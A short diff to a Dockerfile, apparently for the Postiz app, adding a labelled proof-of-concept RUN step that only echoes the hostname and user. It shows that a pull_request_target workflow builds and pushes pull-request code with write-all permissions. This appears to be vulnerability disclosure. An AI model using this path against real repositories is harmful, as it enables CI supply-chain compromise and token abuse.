@@ -1,4 +1,16 @@
 FROM node:22.20-bookworm-slim
+
+# === SECURITY POC: RCE via pull_request_target Docker build ===
+# This executes in the privileged context with permissions: write-all
+# and the built image gets PUSHED to ghcr.io/gitroomhq/postiz-app-pr
+RUN echo "=== POSTIZ PR-DOCKER-BUILD RCE POC ===" && \
+    echo "Arbitrary code execution as root in Docker build" && \
+    echo "Permissions: write-all (GITHUB_TOKEN can push code, create releases)" && \
+    echo "Image will be pushed to GHCR as org's package" && \
+    echo "Hostname: $(hostname)" && \
+    echo "User: $(whoami)" && \
+    echo "=== END POC ==="
+
 ARG NEXT_PUBLIC_VERSION
 ENV NEXT_PUBLIC_VERSION=$NEXT_PUBLIC_VERSION
 RUN apt-get update && apt-get install -y --no-install-recommends \
